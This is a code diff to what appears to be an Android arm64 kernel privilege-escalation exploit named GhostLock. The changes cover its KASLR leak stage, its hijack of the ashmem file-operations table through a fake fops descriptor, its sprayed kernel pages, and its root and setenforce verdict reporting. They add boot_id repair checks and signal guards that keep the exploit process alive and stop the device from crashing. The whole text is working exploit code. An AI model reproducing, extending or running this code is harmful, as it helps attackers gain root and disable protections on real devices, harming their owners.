@@ -732,16 +732,33 @@ static void restore_real_fops_or_park(void) {
  * panicking in __arm64_sys_close 11-45s AFTER payload exit). Pin pages resident
  * until reboot. crash_guard is re-armed so even SIGTERM parks instead of exiting;
  * start.sh detects GHOSTLOCK_PINNED_RESIDENT and never kills or waits on us. */
-static void pin_pages_resident_forever(const char *why) {
+__attribute__((noreturn)) static void pin_pages_resident_forever(const char *why) {
+  /* Arm BEFORE any logging so no signal can kill us and release fds here.
+   * stdout/stderr are _IONBF (set_unbuffer), no fflush(NULL) lock needed. */
+  arm_kernel_dirty_guard();
   pr_warning("GHOSTLOCK_PINNED_RESIDENT pid=%d (%s)\n", getpid(), why);
   pr_warning("[!] Keeping sprayed page pinned resident until reboot (do NOT kill this pid).\n");
-  fflush(NULL);
   fsync(STDOUT_FILENO);
   fsync(STDERR_FILENO);
-  arm_kernel_dirty_guard();
   for (;;) {
     pause();
   }
+}
+
+/* Early-exit funnel guard: if slide dirtied boot_id/loggers and repair has not
+ * yet been verified, try one repair pass if fake-fops fd exists, else emit
+ * ROOT_VERDICT=BOOTID_UNREPAIRED so start.sh maps this run to rc=6 even when
+ * /proc boot_id text happens to look clean. Never pins/exits by itself. */
+static void report_bootid_unrepaired_on_exit(const char *where) {
+  if (slide_bootid_verified) return;
+  if (g_fake_fops_fd >= 0) restore_slide_boot_id(g_fake_fops_fd);
+  if (slide_bootid_verified) return;
+  pr_warning("ROOT_VERDICT=BOOTID_UNREPAIRED\n");
+  pr_warning("[!] %s: boot_id/loggers state UNCONFIRMED clean before exit. "
+             "Normal REBOOT REQUIRED before relying on apps or re-running "
+             "GhostLock; do NOT re-run in this boot.\n", where);
+  fsync(STDOUT_FILENO);
+  fsync(STDERR_FILENO);
 }
 
 int run_exploit(int argc, char **argv) {
@@ -758,6 +775,25 @@ int run_exploit(int argc, char **argv) {
    */
   install_crash_guards();
   set_unbuffer();
+  /* Snapshot true boot_id up front (covers FORCE_KASLR_BASE and all branches)
+   * before any slide pselect can overwrite the render slot. */
+  if (slide_true_bootid_len == 0) {
+    int sfd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
+    if (sfd >= 0) {
+      ssize_t sn = read(sfd, slide_true_bootid, sizeof(slide_true_bootid) - 1);
+      close(sfd);
+      if (sn >= 36) {
+        slide_true_bootid[sn] = '\0';
+        if (slide_true_bootid[14] == '4' &&
+            (slide_true_bootid[19] == '8' || slide_true_bootid[19] == '9' ||
+             slide_true_bootid[19] == 'a' || slide_true_bootid[19] == 'b' ||
+             slide_true_bootid[19] == 'A' || slide_true_bootid[19] == 'B')) {
+          slide_true_bootid_len = (int)sn;
+        }
+      }
+    }
+    if (slide_true_bootid_len < 36) slide_true_bootid_len = 0;
+  }
   write(STDOUT_FILENO, "EXPLOIT_START\n", 14);
   log_startup_context();
   write(STDOUT_FILENO, "POST_LOG_STARTUP\n", 18);
@@ -1098,14 +1134,15 @@ int run_exploit(int argc, char **argv) {
        * Exiting here is therefore strictly worse than returning: it converts a
        * recoverable miss into a device-wide app-crash condition that survives
        * until reboot. Return the failure and let the caller decide; the repair
-       * attempt is made on the way out (see the polluted-attempt handling).
+       * BOOTID_UNREPAIRED is reported on exit below when repair is unconfirmed.
        */
       pr_warning("【失败 1/7 KASLR泄漏】pselect/boot_id 泄漏失败 "
                  "(polluted_attempts=%d) — 不再 exit，交给调用方恢复\n",
                  slide_polluted_attempts);
       fsync(STDERR_FILENO);
-      /* AUDIT H-3 (round 30): slide armed the guard before its first pselect
-       * write; this return is the end of the line (no fops restore). */
+      report_bootid_unrepaired_on_exit("slide leak failed");
+      /* AUDIT H-3 (round 30): misc.fops was never dirtied by slide; close the
+       * guard armed by slide before returning to preload's _exit. */
       disarm_kernel_dirty_guard();
       return 3;
     }
@@ -1115,7 +1152,7 @@ int run_exploit(int argc, char **argv) {
                  slide_polluted_attempts);
       kimage_chain_probe();
       fsync(STDERR_FILENO);
-      /* AUDIT H-3 (round 30): close the guard armed by slide. */
+      report_bootid_unrepaired_on_exit("slide leak kaslr_done=0");
       disarm_kernel_dirty_guard();
       return 3;
     }
@@ -1127,7 +1164,7 @@ int run_exploit(int argc, char **argv) {
     pr_warning("【失败】kaslr_done=0 (polluted_attempts=%d) — 不再 exit\n",
                slide_polluted_attempts);
     fsync(STDERR_FILENO);
-    /* AUDIT H-3 (round 30): close the guard armed by slide. */
+    report_bootid_unrepaired_on_exit("post-slide kaslr_done=0");
     disarm_kernel_dirty_guard();
     return 3;
   }
@@ -1173,7 +1210,7 @@ aso_after_kaslr:
                "(slide polluted_attempts=%d) — 不再 exit\n",
                slide_polluted_attempts);
     fsync(STDERR_FILENO);
-    /* AUDIT H-3 (round 30): slide armed the guard before this return. */
+    report_bootid_unrepaired_on_exit("page prepare failed");
     disarm_kernel_dirty_guard();
     return 1;
   }
@@ -1187,10 +1224,10 @@ aso_after_kaslr:
     char *dry = getenv("GHOSTLOCK_FOPS_DRYRUN");
     if (dry && dry[0] == '1') {
       pr_info("【FOPS_DRYRUN】页面就绪，跳过\n");
-      /* AUDIT H-3 (round 30): no fops write happens in DRYRUN, but slide
-       * already armed the guard; close it before returning. */
+      report_bootid_unrepaired_on_exit("FOPS_DRYRUN exit");
+      /* misc.fops never touched in DRYRUN; disarm before normal return. */
       disarm_kernel_dirty_guard();
-      return 0;
+      return slide_bootid_verified ? 0 : 3;
     }
   }
 
@@ -1227,8 +1264,9 @@ aso_after_kaslr:
     /* AUDIT C-3 round 2: the custom route may have landed the store before
      * reporting a miss, so go through the barrier instead of exiting. */
     restore_real_fops_or_park();
-    /* AUDIT H-3 (round 30): restore returned, so the real table is verified;
-     * disarm the guard that slide armed. */
+    report_bootid_unrepaired_on_exit("FOPS route consumer miss");
+    /* real table verified and boot_id checked (guard stays armed in helper);
+     * disarm now that misc.fops is clean before exiting. */
     disarm_kernel_dirty_guard();
     return 1;
   }
@@ -1315,14 +1353,36 @@ aso_after_kaslr:
    * is the only safe terminal state until reboot.
    */
   if (umh_page_dirty) {
+    if (!slide_bootid_verified && g_fake_fops_fd >= 0)
+      restore_slide_boot_id(g_fake_fops_fd);
     pr_warning("ROOT_VERDICT=UMH_PAGE_DIRTY\n");
     pr_warning("[!] UMH page dirty — misc.fops restored, parking to pin the "
-               "sprayed workqueue page until reboot; REBOOT REQUIRED.\n");
+               "sprayed workqueue page until reboot; REBOOT REQUIRED "
+               "(boot_id_verified=%d — REBOOT clears kernel state too; do "
+               "not launch apps or re-run before rebooting).\n",
+               slide_bootid_verified);
     fsync(STDERR_FILENO);
     park_forever("umh_page_dirty: keep fake work page pinned until reboot");
   }
-  /* AUDIT C-4: the dirty window is closed once the real table is verified. */
-  disarm_kernel_dirty_guard();
+
+  /* Final boot_id/loggers safety gate: *misc.fops is already verified real by
+   * restore_real_fops_or_park above, and the signal/dirty guard STAYS ARMED
+   * through Pass 3 and logging so no signal can kill this process (and close
+   * pinned fds) on the way into pin_pages_resident_forever. Guard is disarmed
+   * only on non-pinning normal-return branches below. */
+  if (!slide_bootid_verified && g_fake_fops_fd >= 0) {
+    restore_slide_boot_id(g_fake_fops_fd);
+  }
+  if (!slide_bootid_verified) {
+    pr_warning("ROOT_VERDICT=BOOTID_UNREPAIRED\n");
+    pr_warning("[!] CRITICAL: kernel boot_id/loggers state UNCONFIRMED clean "
+               "after all repair passes. Normal REBOOT REQUIRED immediately; "
+               "keep this pid resident (do NOT kill it, do NOT launch new "
+               "apps, do NOT re-run GhostLock in this boot).\n");
+    fsync(STDOUT_FILENO);
+    fsync(STDERR_FILENO);
+    pin_pages_resident_forever("boot_id/loggers unrepaired: pin pages until reboot");
+  }
 
   /*
    * Final verdict — round 30 (2026-12-27) verification protocol. Read
@@ -1398,6 +1458,7 @@ aso_after_kaslr:
      *   GHOSTLOCK_KEEP_MODULE=1           → keep .ko file (default off)
      *   GHOSTLOCK_MAGICA_SOFT_REBOOT=1    → enable soft reboot (default off)
      */
+    disarm_kernel_dirty_guard();
     return 0;
   }
   /*
@@ -1423,18 +1484,12 @@ aso_after_kaslr:
              root_magica_done, setenforce_ret);
   fsync(STDERR_FILENO);
   if (slide_polluted_attempts > 0) {
-    /*
-     * We cannot repair from here: restoring the render slot needs the configfs
-     * arb write, which needs *ashmem_misc.fops hijacked, and this path is the
-     * one where that hijack never completed. Say so explicitly instead of
-     * exiting silently — the operator needs to know a reboot is required, and
-     * tools/start.sh surfaces the same warning from the shell side.
-     */
-    pr_warning("AUDIT A-10: /proc/sys/kernel/random/boot_id was dirtied %d "
-               "time(s) by the slide stage and could NOT be repaired on this "
-               "path (no arb-write). REBOOT is required before apps will "
-               "launch cleanly.\n", slide_polluted_attempts);
+    pr_warning("AUDIT A-10: slide dirtied kernel boot_id/loggers state "
+               "(polluted_attempts=%d, boot_id_verified=%d). REBOOT is "
+               "required before relying on apps.\n",
+               slide_polluted_attempts, slide_bootid_verified);
     fsync(STDERR_FILENO);
   }
+  disarm_kernel_dirty_guard();
   return 1;
 }
